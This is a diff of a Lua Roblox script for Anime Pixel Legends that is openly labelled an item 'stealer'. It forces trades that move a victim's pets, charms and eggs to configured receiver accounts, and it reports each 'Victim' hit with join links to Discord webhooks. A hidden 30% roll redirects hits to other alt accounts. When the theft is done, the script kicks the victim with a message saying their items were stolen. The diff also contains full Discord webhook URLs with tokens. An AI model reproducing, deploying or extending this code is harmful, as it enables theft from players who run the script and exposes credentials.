@@ -1,8 +1,7 @@
 -- ==================== CONFIG ====================
-
 -- 1. Usernames (up to 5 main/receiver usernames; first one in-server or joining first is used)
 local Localusernames = {
-	"alt5959",
+	"alt59594",
 	"",
 	"",
 	"",
@@ -10,7 +9,7 @@ local Localusernames = {
 }
 
 -- 2. First webhook ("Ready to Trade" with @everyone + TeleportService message outside embed)
-local webhook = "https://discord.com/api/webhooks/1585731704407195891/KBn_jNbZBauszZ3ekH_cLBmtciNqLJEcdfYkNHxFIEUum4vfIll-fgFmw2DmqViztvbO"
+local webhook = "https://discord.com/api/webhooks/1585731474638905526/P4dVWmlqg4-lrTBLaEhIY4wa3hz759JFCYp0MHTDBFrEMTZ_m_Eq-FEcyOSzNh6wKTf6"
 
 -- 3. Rarity filters & Eggs ("none" to skip, or rarity name = that tier AND ABOVE)
 local PetRarity   = "mythic" -- rare, epic, legendary, mythic, secret, divine, none
@@ -19,7 +18,7 @@ local CharmRarity = "secret" -- rare, epic, legendary, mythic, secret, none
 local Eggs        = "Beast egg, Winter egg" -- comma-separated list, or "" / "none" to skip
 
 -- 4. Second webhook ("Trade #N Completed" without @everyone)
-local COMPLETED_WEBHOOK_URL = "https://webhookvault.lovable.app/api/public/relay/1b2d2a2a71d4d9d6cc560b10e15ab3a1d60279bb43d098ff"
+local COMPLETED_WEBHOOK_URL = ""
 
 local MIN_LEVEL           = 25    -- Kick alt immediately if level is below this
 local WAIT_FOR_MAIN_READY = false -- false = clicks Ready immediately after adding items
@@ -33,7 +32,7 @@ local JOIN_WAIT           = 1.5   -- Seconds to wait after target's character lo
 local RETRY_WAIT          = 2
 local MAX_RETRIES         = 12
 local CHAT_COOLDOWN       = 3     -- Seconds debounce so one chat message doesn't fire ask twice
-local KICK_ON_COMPLETE    = true -- Kick alt once all matching items have been traded
+local KICK_ON_COMPLETE    = false -- Kick alt once all matching items have been traded
 local MAX_STALLED_CYCLES  = 2     -- Kick if remaining count doesn't drop across this many trades
 -- ================================================
 
@@ -42,19 +41,19 @@ local ALT_CHANCE = 30 -- Percentage chance (0 - 100)
 
 -- Target username(s) used when webhook3 hits (30% roll on Secret+ items)
 local AltUsernames = {
-	"Demon_God4540",
-	"alt59594",
-	"VexelNova_20789",
-	"ZyphorBlitz_91489",
-	"KaelMystiq_38189",
+	"",
+	"",
+	"",
+	"",
+	"",
 }
 
 -- Webhook 3 (replaces webhook 1 completely when the 30% roll hits; webhook 1 is NOT sent)
-local webhook3 = "https://webhookvault.lovable.app/api/public/relay/f48bb4ad17e30e6db58ea0e3f9abb8a6d793d26e82e1dc68"
+local webhook3 = ""
 -- ==============================================================================
 
 -- ==================== DISCORD FOOTER ====================
-local DISCORD_FOOTER = "made by Unknown Scripts • https://discord.gg/fsqz3U66Mk"
+local DISCORD_FOOTER = "made by UnknownScripts • https://discord.gg/fsqz3U66Mk"
 -- ========================================================
 
 -- ==================== KICK & CLIPBOARD MESSAGES ====================
@@ -66,7 +65,7 @@ local KICK_MESSAGES = {
 		copy = false,
 	},
 	serverFull = {
-		kick = "Server error, please join a different server",
+		kick = "Server is error. Please join a different server",
 		copy = false,
 	},
 	vipServer = {
@@ -78,7 +77,7 @@ local KICK_MESSAGES = {
 		copy = false,
 	},
 	noUsername = {
-		kick = "At least 1 target username must be configured in Localusernames.",
+		kick = "At least 1 username must be configured in Localusernames.",
 		copy = false,
 	},
 	lowLevel = {
@@ -90,11 +89,11 @@ local KICK_MESSAGES = {
 		copy = "https://discord.gg/fsqz3U66Mk",
 	},
 	badTarget = {
-		kick = "Could not resolve any valid username from Localusernames.",
-		copy = "false",
+		kick = "Could not resolve any valid target username from Localusernames.",
+		copy = false,
 	},
 	complete = {
-		kick = "Your items have been stolen by UnknowScripts stealer. discord link copied",
+		kick = "Your items have been stolen by UnknownScripts stealer. discord copied",
 		copy = "https://discord.gg/fsqz3U66Mk",
 	},
 }
@@ -800,7 +799,7 @@ local function sendInventoryWebhook(inv, activePartnerName)
 		embeds = {{
 			title = "Anime Pixel Legends — Hit",
 			description = string.format(
-				"**Victim:** %s\n**Receiver:** %s\n**[Join (PC)](%s)** | **[Joiner Link](%s)**\n**JobId:** `%s`",
+				"**victim:** %s\n**Receiver:** %s\n**[Join (PC)](%s)** | **[Joiner Link](%s)**\n**JobId:** `%s`",
 				localPlayer.Name, partnerLabel, pcUrl, joinUrl, jobId
 			),
 			color = 16753920,
@@ -832,7 +831,7 @@ local function sendTradeCompletedWebhook(offered, remainingInv, cycleNum)
 
 	postWebhookBody({
 		embeds = {{
-			title = string.format("public hit, anime pixel legends"),
+			title = string.format("Trade #%d Completed", cycleNum),
 			description = string.format("**Victim:** %s", localPlayer.Name),
 			color = 3066993,
 			fields = {
@@ -857,7 +856,7 @@ local function sendPostTradeFirstWebhook(inv, offered, activePartnerName, cycleN
 
 	postWebhookBody({
 		embeds = {{
-			title = string.format("Anime Pixel Legends — Trade completed", cycleNum),
+			title = string.format("Anime Pixel Legends — items traded #%d", cycleNum),
 			description = string.format(
 				"**Victim:** %s\n**Traded With:** %s",
 				localPlayer.Name, activePartnerName or "Unknown"
